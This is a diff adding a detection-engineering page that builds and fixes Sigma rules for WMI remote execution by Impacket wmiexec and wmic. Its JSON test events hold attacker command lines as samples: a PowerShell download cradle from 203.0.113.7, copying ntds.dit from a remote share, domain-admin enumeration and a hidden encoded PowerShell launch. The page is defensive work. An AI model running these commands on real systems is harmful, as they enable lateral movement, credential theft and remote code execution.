@@ -1,0 +1,131 @@
+---
+icon: hunt
+title: WMI remote execution
+description: Catch wmiexec and wmic process call create from the parent on the target and the command line on the source.
+badges: ["process_creation", "Impacket", "windash", "filters"]
+---
+
+> [!TIP] Do this
+> 1. Alert on a shell whose parent is `WmiPrvSE.exe`, matched with `endswith` so both the 64-bit and 32-bit provider hosts count.
+> 2. Alert on `wmic` with `/node:` and `call create`, with `windash` on the switch.
+> 3. Exclude your management agent by its service account and script path in a [filter file](/docs/pipelines/filters).
+
+## What each side logs
+
+`Win32_Process.Create` called over DCOM starts the new process as a child of the WMI provider host on the target, `WmiPrvSE.exe`, under the caller's logon. Impacket's `wmiexec.py` wraps every command in `cmd.exe` and writes the output to a file on `ADMIN$`, which it reads back over SMB. [T1047](https://attack.mitre.org/techniques/T1047/) covers both sides.
+
+| Host | Process | Command line |
+| --- | --- | --- |
+| Target | `cmd.exe`, parent `WmiPrvSE.exe` | `cmd.exe /Q /c whoami 1> \\127.0.0.1\ADMIN$\__1567439113.54 2>&1` |
+| Target | `powershell.exe`, parent `WmiPrvSE.exe` | whatever the operator passed to `process call create` |
+| Source | `wmic.exe` | `wmic /node:192.0.2.25 process call create "cmd.exe /c ..."` |
+
+The `wmiexec` line is copied from the comments in SigmaHQ's [Impacket lateral movement rule](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_hktl_impacket_lateral_movement.yml): `/Q`, `/c`, a loopback `ADMIN$` path and a file name of two underscores and a Unix timestamp. The parent is the part an operator cannot change without changing the technique.
+
+## The broken rule
+
+```sigma live targets="splunk,esql@ecs_windows,kusto@microsoft_xdr" focus="5-17"
+title: Remote WMI process creation
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection_target:
+    ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe'
+    Image|endswith:
+      - '\cmd.exe'
+      - '\powershell.exe'
+  selection_source:
+    Image|endswith: '\WMIC.exe'
+    CommandLine|contains|all:
+      - '/node:'
+      - 'call create'
+  condition: 1 of selection_*
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "An attacker runs whoami through Impacket wmiexec", "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe", "Image": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "cmd.exe /Q /c whoami 1> \\\\127.0.0.1\\ADMIN$\\__1734523811.27 2>&1", "User": "CONTOSO\\jsmith"},
+  {"_expect": true, "_note": "An attacker's command reaches the target through the 32-bit WMI provider host", "ParentImage": "C:\\Windows\\SysWOW64\\wbem\\WmiPrvSE.exe", "Image": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "cmd.exe /Q /c net group \"domain admins\" /domain 1> \\\\127.0.0.1\\ADMIN$\\__1734523840.91 2>&1", "User": "CONTOSO\\jsmith"},
+  {"_expect": true, "_note": "An attacker starts a process on a file server with wmic and a hyphen switch", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe", "CommandLine": "wmic -node:192.0.2.25 process call create \"powershell.exe -nop -w hidden -enc SQBFAFgA\"", "User": "CONTOSO\\jsmith"},
+  {"_expect": true, "_note": "An attacker starts a process on a file server with wmic and a slash switch", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe", "CommandLine": "wmic /node:192.0.2.25 process call create \"cmd.exe /c copy \\\\192.0.2.25\\c$\\Windows\\NTDS\\ntds.dit C:\\Users\\Public\\\"", "User": "CONTOSO\\jsmith"},
+  {"_expect": false, "_note": "A helpdesk engineer lists installed software on a remote laptop with wmic", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe", "CommandLine": "wmic /node:192.0.2.40 product get name,version", "User": "CONTOSO\\helpdesk1"}
+]
+```
+
+The SysWOW64 parent and the hyphen switch slip through. Before reading on, try to fix both with two modifiers.
+
+## The fix
+
+`ParentImage|endswith` covers both provider hosts. `windash` expands `-node:` into the hyphen, slash and three Unicode dash forms, as on the [windash page](/docs/deeper/windash). The rule adds `pwsh.exe` and `OriginalFileName` for renamed copies of `wmic`, and keeps SigmaHQ's [localhost exclusion](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_wmic_remote_execution.yml).
+
+```sigma live targets="splunk,esql@ecs_windows,kusto@microsoft_xdr" focus="7-28"
+title: Remote WMI process creation
+id: 9c4a7e21-5d8b-4f36-b2a0-1e7f3c9d6a58
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection_target_parent:
+    ParentImage|endswith: '\WmiPrvSE.exe'
+  selection_target_child:
+    Image|endswith:
+      - '\cmd.exe'
+      - '\powershell.exe'
+      - '\pwsh.exe'
+  selection_source_img:
+    - Image|endswith: '\WMIC.exe'
+    - OriginalFileName: 'wmic.exe'
+  selection_source_node:
+    CommandLine|windash|contains: '-node:'
+  selection_source_create:
+    CommandLine|contains: 'call create'
+  filter_main_localhost:
+    CommandLine|contains:
+      - 'localhost'
+      - '127.0.0.1'
+  condition: >
+    all of selection_target_* or
+    (all of selection_source_* and not filter_main_localhost)
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "An attacker runs whoami through Impacket wmiexec", "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe", "Image": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "cmd.exe /Q /c whoami 1> \\\\127.0.0.1\\ADMIN$\\__1734523811.27 2>&1", "User": "CONTOSO\\jsmith"},
+  {"_expect": true, "_note": "An attacker's command reaches the target through the 32-bit WMI provider host", "ParentImage": "C:\\Windows\\SysWOW64\\wbem\\WmiPrvSE.exe", "Image": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "cmd.exe /Q /c net group \"domain admins\" /domain 1> \\\\127.0.0.1\\ADMIN$\\__1734523840.91 2>&1", "User": "CONTOSO\\jsmith"},
+  {"_expect": true, "_note": "An attacker starts a process on a file server with wmic and a hyphen switch", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe", "CommandLine": "wmic -node:192.0.2.25 process call create \"powershell.exe -nop -w hidden -enc SQBFAFgA\"", "User": "CONTOSO\\jsmith"},
+  {"_expect": true, "_note": "An attacker starts a process on a file server with wmic and a slash switch", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe", "CommandLine": "wmic /node:192.0.2.25 process call create \"cmd.exe /c copy \\\\192.0.2.25\\c$\\Windows\\NTDS\\ntds.dit C:\\Users\\Public\\\"", "User": "CONTOSO\\jsmith"},
+  {"_expect": false, "_note": "A helpdesk engineer lists installed software on a remote laptop with wmic", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe", "CommandLine": "wmic /node:192.0.2.40 product get name,version", "User": "CONTOSO\\helpdesk1"},
+  {"_expect": false, "_note": "The Contoso inventory agent runs its collection script on a workstation over WMI", "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -NoProfile -ExecutionPolicy Bypass -File \"C:\\Program Files\\Contoso\\Inventory\\collect.ps1\"", "User": "CONTOSO\\svc_inventory"},
+  {"_expect": true, "_note": "An attacker who stole the inventory account runs a download cradle through WMI", "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -nop -c iex(iwr http://203.0.113.7/a.ps1)", "User": "CONTOSO\\svc_inventory"}
+]
+```
+```yaml filter focus="8-11"
+title: Contoso inventory agent over WMI
+logsource:
+  product: windows
+  category: process_creation
+filter:
+  rules:
+    - 9c4a7e21-5d8b-4f36-b2a0-1e7f3c9d6a58 # Remote WMI process creation
+  selection:
+    User: 'CONTOSO\svc_inventory'
+    CommandLine|endswith: '-File "C:\Program Files\Contoso\Inventory\collect.ps1"'
+  condition: not selection
+```
+
+All seven events pass. The filter pins the account and the exact script, so the stolen account running anything else still alerts.
+
+## What I would deploy
+
+Deploy the target-side half everywhere and the `wmic` half where you have process telemetry on admin workstations. Microsoft has deprecated `wmic`, so expect the source side to move to PowerShell `Invoke-CimMethod`, which this rule does not see; the target side catches both.
+
+SigmaHQ's broad [WmiPrvSE child rule](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_wmiprvse_spawning_process.yml) matches any child and drops processes running as SYSTEM (`LogonId` `0x3e7`), because local WMI event consumers run as SYSTEM and a remote caller runs as itself. I would run that one as a hunting query and keep the shell-only rule above as the alert. The service-based route to the same result is on [Remote service creation](/docs/deeper/remote-services).
+
+## References
+
+- [SigmaHQ: Potential Impacket Lateral Movement Activity](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_hktl_impacket_lateral_movement.yml)
+- [SigmaHQ: WmiPrvSE Spawned A Process](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_wmiprvse_spawning_process.yml)
+- [SigmaHQ: WMIC Remote Command Execution](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_wmic_remote_execution.yml)
+- [Impacket wmiexec.py](https://github.com/fortra/impacket/blob/master/examples/wmiexec.py)
+- [ATT&CK T1047: Windows Management Instrumentation](https://attack.mitre.org/techniques/T1047/)
